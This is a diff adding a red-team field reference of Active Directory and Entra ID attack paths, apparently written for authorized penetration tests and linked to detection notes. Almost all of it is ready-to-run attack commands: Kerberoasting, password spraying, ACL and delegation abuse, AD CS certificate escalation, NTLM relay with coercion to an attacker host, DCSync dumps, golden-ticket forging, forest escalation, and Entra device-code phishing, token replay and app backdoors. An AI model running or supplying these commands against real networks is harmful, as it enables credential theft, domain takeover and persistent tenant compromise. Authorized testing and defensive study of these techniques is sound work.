@@ -1,0 +1,257 @@
+activedirectory — Active Directory & Entra ID attack-path field reference
+==========================================================================
+The on-prem-AD-to-cloud altitude: the attack PATHS a domain (and its Entra
+tenant) hands you, ordered the way an internal test walks them — recon →
+credential access → escalation → lateral → domain/forest → tenant. Companion to
+~/hacktheplanet (per-service command syntax, TCP 88/389/445), ~/evasion (the
+hardened-environment AD abuse) and ~/ippsec (the method). The blue-team mirror —
+what each of these trips in Splunk/Sentinel and the Windows event IDs — is
+PURPLE-TEAM.md; the structured, paired-detection view of the same attacks is
+~/companion (`htpx`), which is canonical for the ids referenced in «» below.
+
+Folds in vim/neovim (modeline at the bottom wires it): `ad` to open, `za` toggle
+a fold, `zM` close all, `zR` open all. (`ad` opens read-only by design — see
+~/hacktheplanet's header; use `ad -w` for deliberate editing of the reference.)
+
+SCOPE FIRST. Every path here is for AUTHORIZED internal / red-team / cloud
+assessments with written ROE. AD and Entra attacks are LOUD and often
+destructive (DCSync pulls the whole domain; an RBCD edit mutates a live object) —
+coordinate with the blue team where the ROE requires it, log everything
+(`logshell`), and keep engagement data in ~/engagements. `<dc-ip>`, `<domain>`,
+`<user>`, `<target>` are the fill slots; nothing is substituted into this tracked
+file. certipy here is certipy-ad; nxc is NetExec; the impacket scripts are the
+Kali `impacket-*` names.
+
+
+Enumerate before you touch — the map writes the attack
+++++++++++++++++++++++++++++++++++++++++
+# You cannot plan a path you cannot see. Collect once, early, with creds as soon as
+# you have ANY, and re-collect after every privilege gain — the graph changes.
+#   «bloodhound-collect» «ldap-recon» in the companion; full nxc/ldap syntax in ~/hacktheplanet.
+# BloodHound CE — the collector IS the recon. Mind legacy vs CE (zips don't cross):
+bloodhound-ce-python -c All -d <domain> -u <user> -p <pass> -ns <dc-ip> --zip
+bhce <dc-ip> <user> op://Engagements/<eng>/password <domain>   # the wrapper → loot/bloodhound/
+# nxc as the breadth sweep — null/guest session, users, shares, policy, delegation:
+nxc smb <dc-ip> -u '' -p '' --shares                     # null session
+nxc smb <dc-ip> -u guest -p '' --users --rid-brute       # RID cycling → user list
+nxc ldap <dc-ip> -u <user> -p <pass> --trusted-for-delegation --kerberoasting /dev/stdout
+# The questions BloodHound answers first, in order of payoff:
+#   - "Shortest paths to Domain Admins" from every node you own
+#   - Kerberoastable / AS-REP-roastable users (→ offline crack, below)
+#   - ACL edges you hold: GenericAll, GenericWrite, WriteDacl, WriteOwner, AddKeyCredentialLink
+#   - Unconstrained / constrained / RBCD delegation (→ escalation, below)
+#   - Sessions: where does a DA have a live logon you can steal a token from?
+# No-creds footholds that feed the above:
+#   - Responder + ntlmrelayx (poison LLMNR/NBT-NS/mDNS → relay, see "NTLM relay" below)
+#   - anonymous LDAP / SMB, AS-REP roast (no auth needed), printer/web creds in shares
+////////////////////////////////////////
+
+
+AS-REP roast & Kerberoast — the no-/low-priv ticket cracks
+++++++++++++++++++++++++++++++++++++++++
+# AS-REP roast: any account with "Do not require Kerberos preauth" coughs up a
+# crackable blob with NO valid creds at all. Spray a user list, crack offline.
+#   «asreproast-getnpusers» — pairs to its 4768 (etype 0x17) detection.
+impacket-GetNPUsers <domain>/ -dc-ip <dc-ip> -usersfile users.txt -no-pass -format hashcat
+nxc ldap <dc-ip> -u <user> -p <pass> --asreproast asrep.txt
+hashcat -m 18200 asrep.txt rockyou.txt
+# Kerberoast: with ANY valid domain creds, request TGS for every SPN account and
+# crack the service account's password offline. The bread-and-butter internal win.
+#   «kerberoast-getuserspns» — and mind the etype: an AES-only service account
+#   yields -m 19700, not -m 13100, and never trips an RC4-only (0x17) detection.
+impacket-GetUserSPNs <domain>/<user>:<pass> -dc-ip <dc-ip> -request -outputfile spns.txt
+nxc ldap <dc-ip> -u <user> -p <pass> --kerberoasting spns.txt
+hashcat -m 13100 spns.txt rockyou.txt      # RC4 (0x17); AES128 -m 19600, AES256 -m 19700
+# Targeted Kerberoast: with WRITE over a user, set an SPN, roast, remove it. Turns
+# an ACL edge into a crack when the account had no SPN to begin with.
+certipy-ad account ... # (no SPN path in certipy; use targetedKerberoast.py / addspn + GetUserSPNs)
+# Password spray is the twin — one password, every user, mind the lockout policy:
+nxc smb <dc-ip> -u users.txt -p 'Season2025!' --continue-on-success   # watch badPwdCount
+#   kerbrute is quieter (no 4625 on a bad AS-REQ pre-auth): see ~/hacktheplanet §Kerberos.
+////////////////////////////////////////
+
+
+ACL / DACL abuse — the write you hold IS the escalation
+++++++++++++++++++++++++++++++++++++++++
+# BloodHound's "Outbound Object Control" edges are the quiet path to DA: no exploit,
+# just AD doing what the ACL says. Map the edge → the primitive it grants.
+#   GenericAll / GenericWrite over a USER   → targeted Kerberoast, or set a password:
+net rpc password "<target>" "NewP@ss1" -U "<domain>"/"<user>"%"<pass>" -S <dc-ip>
+#   GenericAll over a GROUP                 → add yourself to it:
+nxc ldap <dc-ip> -u <user> -p <pass> -M add-member -o group=<group> member=<user>
+#   GenericWrite / AddKeyCredentialLink over USER or COMPUTER → Shadow Credentials (below)
+#   WriteDacl / WriteOwner over an OBJECT   → grant yourself GenericAll, then as above:
+impacket-dacledit -action write -rights FullControl -principal <user> -target <target> \
+  '<domain>/<user>:<pass>' -dc-ip <dc-ip>
+#   GenericAll over a COMPUTER              → RBCD (below), or read its LAPS password:
+nxc ldap <dc-ip> -u <user> -p <pass> -M laps
+#   ForceChangePassword                     → net rpc password, as above
+# bloodyAD is the one-tool front for most of these when you have it:
+bloodyAD -u <user> -p <pass> -d <domain> --host <dc-ip> add groupMember <group> <user>
+////////////////////////////////////////
+
+
+Shadow Credentials & delegation — key trust and S4U
+++++++++++++++++++++++++++++++++++++++++
+# Shadow Credentials: with GenericWrite/GenericAll over a target, write your OWN key
+# into msDS-KeyCredentialLink and auth as it via PKINIT — no password reset, no
+# touching its creds. The cleanest "I have write, give me its hash" move.
+#   «shadow-credentials-certipy» — pairs to its 5136 (attribute write) detection.
+certipy-ad shadow auto -u <user>@<domain> -p <pass> -account <target> -dc-ip <dc-ip>
+pywhisker -d <domain> -u <user> -p <pass> --target <target> --action add   # non-certipy route
+# Unconstrained delegation: a host with it caches the TGT of anyone who authenticates
+# to it. Coerce a DC to auth to you (see NTLM relay / coerce), capture its TGT, DCSync.
+#   Rubeus monitor on the host; or krbrelayx.py on Linux with the host's key.
+# Constrained delegation (S4U): an account allowed to delegate to a service can request
+# a ticket AS ANY USER to that service's SPN. If it can delegate to a DC service → DA.
+impacket-getST -spn cifs/<dc-fqdn> -impersonate Administrator \
+  '<domain>/<svc$>:<pass>' -dc-ip <dc-ip>
+# RBCD — the write-driven delegation: with write over a target COMPUTER's
+# msDS-AllowedToActOnBehalfOfOtherIdentity, point it at a machine account you control,
+# then S4U to impersonate anyone to that computer. MachineAccountQuota default = 10.
+#   «rbcd-impacket» — pairs to its 5136 detection; mind the domain password policy.
+impacket-addcomputer -computer-name 'PWN$' -computer-pass 'P@ss123' '<domain>/<user>:<pass>' -dc-ip <dc-ip>
+impacket-rbcd -delegate-from 'PWN$' -delegate-to '<target>$' -action write '<domain>/<user>:<pass>' -dc-ip <dc-ip>
+impacket-getST -spn cifs/<target-fqdn> -impersonate Administrator '<domain>/PWN$:P@ss123' -dc-ip <dc-ip>
+////////////////////////////////////////
+
+
+AD CS — the certificate escalations (ESC1–ESC16)
+++++++++++++++++++++++++++++++++++++++++
+# AD CS misconfigurations turn a low-priv user into DA via a certificate that
+# authenticates as someone else. Always find first — certipy names the ESC for you.
+#   «adcs-esc1-certipy» — the <CA-name>/<template> come from `find`, not your env.
+certipy-ad find -u <user>@<domain> -p <pass> -dc-ip <dc-ip> -vulnerable -stdout
+# ESC1  enrollee supplies SAN → request a cert AS a domain admin, then auth for a TGT+hash:
+certipy-ad req -u <user>@<domain> -p <pass> -ca <CA-name> -template <vuln-template> \
+  -upn administrator@<domain> -dc-ip <dc-ip>
+certipy-ad auth -pfx administrator.pfx -dc-ip <dc-ip>          # → TGT + NT hash
+# ESC2/3  Any Purpose / Enrollment Agent EKU → request on behalf of others (-on-behalf-of)
+# ESC4  you have WRITE over a template → make it ESC1, abuse, restore:
+certipy-ad template -u <user>@<domain> -p <pass> -template <template> -save-old   # then req as ESC1
+# ESC6  CA has EDITF_ATTRIBUTESUBJECTALTNAME2 → SAN on ANY template (patched by CVE-2022-26923)
+# ESC7  you hold ManageCA/ManageCertificates → approve your own failed SAN request, or ESC7→ESC1
+# ESC8  HTTP enrollment + no channel binding → NTLM RELAY to the CA web endpoint (see NTLM relay):
+certipy-ad relay -target http://<ca-host>/certsrv/ -template DomainController   # coerce a DC → its cert
+# ESC9/10  no-security-extension / weak cert mapping → auth as a user you can reset + remap
+# ESC11  RPC enrollment, no packet encryption → relay to the ICPR RPC endpoint (certipy relay -target rpc://)
+# ESC13  enrollment-permitted OID group-linked template → cert grants the linked group's rights
+# ESC15 (CVE-2024-49019 "EKUwu") V1 template + schema v1 → inject EKU/SAN via application policies
+# ESC16  CA disables the SID security extension globally → UPN-swap mapping like ESC9, tenant-wide
+#   (ESC13/15/16 land in certipy v5.0+; ESC17 in v5.1.0.)
+////////////////////////////////////////
+
+
+NTLM relay & authentication coercion — no cracking required
+++++++++++++++++++++++++++++++++++++++++
+# You don't need the password if you can make a victim authenticate TO you and relay
+# it onward. Coercion forces the auth; relay aims it at a target that accepts NTLM.
+#   «coerce-petitpotam» «ntlm-relay-ntlmrelayx» — full ntlmrelayx syntax in ~/hacktheplanet.
+# 1) Stand up the relay first — aim it where NTLM still lands and signing is OFF:
+impacket-ntlmrelayx -t ldaps://<dc-ip> --delegate-access   # relay a computer → RBCD on itself
+impacket-ntlmrelayx -t http://<ca-host>/certsrv/ -template DomainController   # ESC8 → DC cert
+impacket-ntlmrelayx -tf targets.txt -smb2support -c 'powershell -enc ...'      # SMB, no signing
+# 2) Then coerce a victim (ideally a DC machine account) to authenticate to the relay:
+coercer coerce -u <user> -p <pass> -t <victim> -l <your-ip> -d <domain>        # all methods
+impacket-petitpotam <your-ip> <victim>          # MS-EFSRPC (PetitPotam)
+printerbug.py '<domain>/<user>:<pass>'@<victim> <your-ip>   # MS-RPRN (spooler)
+dfscoerce.py -u <user> -p <pass> <your-ip> <victim>         # MS-DFSNM
+# 3) Find where signing is off first (relay only lands there):
+nxc smb <cidr> -u <user> -p <pass> --gen-relay-list targets.txt   # SMB-signing:False hosts
+////////////////////////////////////////
+
+
+Credential access on the box — dump, then reuse
+++++++++++++++++++++++++++++++++++++++++
+# Once you're admin on A host, harvest everything and pivot. These are the dumps the
+# rest of the domain unlocks. Full on-host syntax (secretsdump, LSASS, SAM) in ~/hacktheplanet.
+#   «dcsync-secretsdump» «shadow-dump-credaccess».
+# SAM + LSA secrets + cached domain creds, remote, over the admin $:
+impacket-secretsdump '<domain>/<user>:<pass>'@<target>           # or -hashes :<NThash>
+nxc smb <target> -u <user> -p <pass> --sam --lsa --dpapi
+# DCSync — replicate secrets straight off a DC (needs DS-Replication rights; DA/
+# Enterprise Admin, or an ACL edge that grants them). Pulls krbtgt → golden tickets:
+impacket-secretsdump '<domain>/<user>:<pass>'@<dc-ip> -just-dc-user krbtgt
+impacket-secretsdump '<domain>/<user>:<pass>'@<dc-ip> -just-dc        # the whole domain
+# LAPS / gMSA — the "right" creds you can often just read with the right ACL:
+nxc ldap <dc-ip> -u <user> -p <pass> -M laps         # LAPS local-admin passwords
+nxc ldap <dc-ip> -u <user> -p <pass> --gmsa          # gMSA managed passwords → the account's NT hash
+////////////////////////////////////////
+
+
+Lateral movement & persistence — reuse without cracking
+++++++++++++++++++++++++++++++++++++++++
+# A hash is a key. Pass it, spray it, forge it. nxc is the sweep; impacket is the exec.
+#   pth-lateral / evil-winrm / wmiexec syntax in ~/hacktheplanet; golden/silver «golden-ticket» «silver-ticket».
+nxc smb <cidr> -u <user> -H <NThash> --local-auth          # where does this local hash land admin?
+impacket-wmiexec '<domain>/<user>@<target>' -hashes :<NThash>     # PtH exec, no password
+evil-winrm -i <target> -u <user> -H <NThash>               # interactive, WinRM
+# Tickets (forge after you own krbtgt / a service account):
+#   Golden — forge a TGT as anyone with the krbtgt hash (domain-wide, until krbtgt rotates twice):
+impacket-ticketer -nthash <krbtgt-hash> -domain-sid <sid> -domain <domain> Administrator
+#   Silver — forge a TGS to ONE service with that service account's hash (quieter, no DC contact):
+impacket-ticketer -nthash <svc-hash> -domain-sid <sid> -domain <domain> -spn cifs/<target-fqdn> Administrator
+export KRB5CCNAME=Administrator.ccache; impacket-wmiexec -k -no-pass '<domain>/Administrator'@<target-fqdn>
+# Persistence that survives a reset: Shadow Creds (above), DCShadow «dcshadow», AdminSDHolder,
+# a cert you minted (valid for the template's lifetime even after the password changes).
+////////////////////////////////////////
+
+
+Domain & forest — DA is not the top
+++++++++++++++++++++++++++++++++++++++++
+# Enterprise Admin, child→parent, and cross-forest trusts are the real ceiling.
+# Child domain compromise → forest root via the SID history in a forged ticket:
+#   Golden ticket + Enterprise Admins SID (519) of the ROOT via -extra-sids:
+impacket-ticketer -nthash <child-krbtgt> -domain-sid <child-sid> -domain child.<domain> \
+  -extra-sids <root-sid>-519 Administrator
+# Trust key abuse → forge an inter-realm TGT across a trust (-spn krbtgt/<trusted-domain>).
+# Map trusts and their direction/transitivity BEFORE you assume a path:
+nxc ldap <dc-ip> -u <user> -p <pass> -M enum_trusts
+impacket-dsdump / bloodhound "Cross-domain" edges       # BloodHound shows the forest graph
+# PKINIT across trusts, foreign-group membership, and unconstrained-delegation on a
+# trusting forest's DC are the quiet routes — read ~/evasion §"advanced AD" for the
+# hardened-environment versions (PAC, FAST/Kerberos armoring, selective auth).
+////////////////////////////////////////
+
+
+Entra ID / Microsoft 365 — the tenant the domain hangs off
+++++++++++++++++++++++++++++++++++++++++
+# Hybrid identity means on-prem AD and the Entra tenant are two doors to the same
+# rooms. Cloud has no port — the per-attack + detection pairs live in ~/companion
+# (`htpx`), browsed by section "Microsoft 365 / Entra ID". ROADtools is installed.
+#   «entra-directory-role» «azure-vm-runcommand» «azure-keyvault-secret-dump».
+# Recon the tenant (often unauthenticated — tenant id, domains, user existence):
+roadrecon auth -u <user>@<tenant> -p <pass>    &&  roadrecon gather    # → roadrecon.db
+roadrecon gui                                   # the BloodHound-for-Entra graph
+AADInternals / o365spray / TREVsward            # tenant/user enum, password spray
+# Device-code phishing — the highest-yield initial access: send the user a legit
+# device-code prompt, they approve, you get their tokens (no password, often MFA-passing):
+roadtx devicecode -c <client-id> -r https://graph.microsoft.com
+# Token & PRT abuse — once you have a token or a Primary Refresh Token, be the user:
+roadtx gettokens --prt <prt> --prt-sessionkey <key>      # PRT → access tokens
+roadtx browserprtauth / roadtx keepassxc                 # ride the PRT into SSO apps
+# App / service-principal abuse — the durable tenant backdoor:
+#   add your own credential (secret/cert) to an app you can edit → auth AS that app;
+#   consent-grant phishing (illicit OAuth) → long-lived delegated Graph access.
+az ad app credential reset --id <app-id>                 # if you hold the rights (Azure CLI)
+# Privileged role grant — persistence that survives the victim admin's reset:
+#   «entra-directory-role» — Privileged Authentication Administrator is the quiet GA-equivalent.
+# ARM ↔ Entra pivot — a VM RunCommand or Key Vault secret is code-exec / creds in the
+# subscription; Managed Identities are the cloud twin of a service account's hash.
+az vm run-command invoke -g <rg> -n <vm> --command-id RunShellScript --scripts '...'
+////////////////////////////////////////
+
+
+The paths, condensed — what to reach for, when
+++++++++++++++++++++++++++++++++++++++++
+# No creds        → Responder+relay · AS-REP roast · anon LDAP/SMB · device-code (cloud)
+# Any domain creds→ BloodHound · Kerberoast · spray · find ACL edges · certipy find
+# An ACL edge     → Shadow Creds · targeted Kerberoast · RBCD · dacledit → GenericAll
+# A vuln template → the matching ESC (find names it) · ESC8/11 via relay
+# Local admin     → secretsdump · LAPS/gMSA read · token/ticket theft · pivot with the hash
+# krbtgt          → golden ticket · DCSync the domain · SID-history to forest root
+# A cloud token   → roadrecon · PRT/token replay · app-credential backdoor · role grant
+# Rule of the loop (from ~/ippsec): collect → own one node → RE-collect → repeat. The
+# graph after your last win is a different graph. Report as you go (`note`, then mkreport).
+
+# vim: set fdm=marker fmr=++++++++++++++++++++++++++++++++++++++++,//////////////////////////////////////// fdl=0 :
